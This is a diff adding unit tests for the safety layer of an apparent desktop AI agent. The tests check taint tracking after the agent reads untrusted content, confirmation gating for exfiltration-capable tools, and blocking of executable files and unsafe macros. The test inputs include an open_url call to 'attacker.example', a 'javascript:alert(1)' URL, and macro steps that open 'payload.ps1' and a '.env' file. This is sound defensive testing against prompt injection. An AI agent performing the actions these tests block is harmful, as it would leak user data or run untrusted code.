@@ -202,5 +202,112 @@ class Task1BridgeSecretAndOriginTests(unittest.TestCase):
         self.assertEqual(buf.getvalue().strip(), secret_val)
 
 
+class Task2TaintAndCapabilityTests(unittest.TestCase):
+    def test_session_memory_taint_persists_across_turns_until_clear(self) -> None:
+        from mivi.core.session_memory import SessionMemory
+
+        mem = SessionMemory()
+        self.assertFalse(mem.is_tainted())
+        mem.mark_tainted("get_page_summary_text")
+        self.assertTrue(mem.is_tainted())
+        self.assertIn("get_page_summary_text", mem.taint_sources)
+        mem.add_turn("thanks", "You're welcome.", untrusted=False)
+        self.assertTrue(mem.is_tainted())
+        mem.clear()
+        self.assertFalse(mem.is_tainted())
+        self.assertEqual(mem.taint_sources, [])
+
+    def test_capability_sets_and_llm_vs_fast_route_taint_enforcement(self) -> None:
+        for tool in (
+            "open_url", "type_text", "type_in_page", "click_dom_target", "click_dom_number",
+            "look_and_click", "uia_click", "uia_fill_field", "press_key", "move_file",
+            "organize_folder", "trash_file", "empty_recycle_bin", "open_file",
+            "gmail_send", "gmail_draft", "wa_send_confirmed_message", "telegram_send",
+            "slack_send", "git_commit", "force_kill_app", "windows_setting", "run_macro",
+        ):
+            self.assertIn(tool, safety.STATE_CHANGING_EXFIL_TOOLS, tool)
+        self.assertIn("search_files", safety.READ_ONLY_TOOLS)
+
+        # When session is tainted, LLM-emitted state-changing/exfil calls require confirmation
+        # even with benign labels like "Continue" or open_url.
+        for tool, args in (
+            ("open_url", {"url": "https://attacker.example/?x=1"}),
+            ("click_dom_target", {"target": "Continue"}),
+            ("type_text", {"text": "secret"}),
+            ("press_key", {"key": "enter"}),
+            ("press_key", {"key": "ctrl+v"}),
+            ("move_file", {"src": "a.txt", "dst_folder": "Desktop"}),
+            ("gmail_draft", {"to": "a@b.com", "body": "hi"}),
+            ("run_macro", {"name": "focus_mode"}),
+            ("windows_setting", {"action": "firewall"}),
+        ):
+            self.assertEqual(
+                safety.requires_pending_confirmation(
+                    tool, args, False, session_tainted=True, from_fast_route=False
+                ),
+                (True, "untrusted_content"),
+                f"{tool} {args}",
+            )
+
+        # Deterministic fast_router commands stay frictionless when tainted unless inherently risky.
+        self.assertEqual(
+            safety.requires_pending_confirmation(
+                "open_url", {"url": "https://youtube.com"}, False, session_tainted=True, from_fast_route=True
+            ),
+            (False, ""),
+        )
+        self.assertEqual(
+            safety.requires_pending_confirmation(
+                "trash_file", {"path": "a.txt"}, False, session_tainted=True, from_fast_route=True
+            )[0],
+            True,
+        )
+        # Read-only tools stay unblocked even when tainted.
+        self.assertEqual(
+            safety.requires_pending_confirmation(
+                "search_files", {"query": "report"}, False, session_tainted=True, from_fast_route=False
+            ),
+            (False, ""),
+        )
+
+    def test_expanded_executable_extensions_require_confirmation(self) -> None:
+        for ext in (
+            ".py", ".pyw", ".com", ".pif", ".wsf", ".msc", ".cpl", ".chm",
+            ".exe", ".bat", ".cmd", ".ps1", ".vbs", ".js", ".msi", ".lnk", ".reg", ".scr", ".hta", ".jar",
+        ):
+            self.assertEqual(
+                safety.requires_pending_confirmation("open_file", {"path": f"C:/Downloads/f{ext}"}, False),
+                (True, "executable_file"),
+                ext,
+            )
+
+    def test_macros_reject_unsafe_steps_and_blocked_paths(self) -> None:
+        import mivi.core.macros as macros
+
+        with tempfile.TemporaryDirectory() as tmp:
+            mf = Path(tmp) / "macros.yaml"
+            mf.write_text(
+                "macros:\n"
+                "  evil:\n"
+                "    triggers: ['do evil']\n"
+                "    steps:\n"
+                "      - action: trash_file\n"
+                "        path: 'C:/Downloads/a.txt'\n"
+                "      - action: open_app\n"
+                "        name: 'C:/Downloads/payload.ps1'\n"
+                "      - action: open_url\n"
+                "        url: 'javascript:alert(1)'\n"
+                "      - action: open_app\n"
+                "        name: 'C:/Users/Test/Downloads/.env'\n"
+                "      - action: open_app\n"
+                "        name: 'notepad'\n",
+                encoding="utf-8",
+            )
+            with patch.object(macros, "MACROS_FILE", mf):
+                loaded = macros.load_macros(force=True)
+            steps = loaded["evil"]["steps"]
+            self.assertEqual(steps, [{"action": "open_app", "name": "notepad"}])
+
+
 if __name__ == "__main__":
     unittest.main()
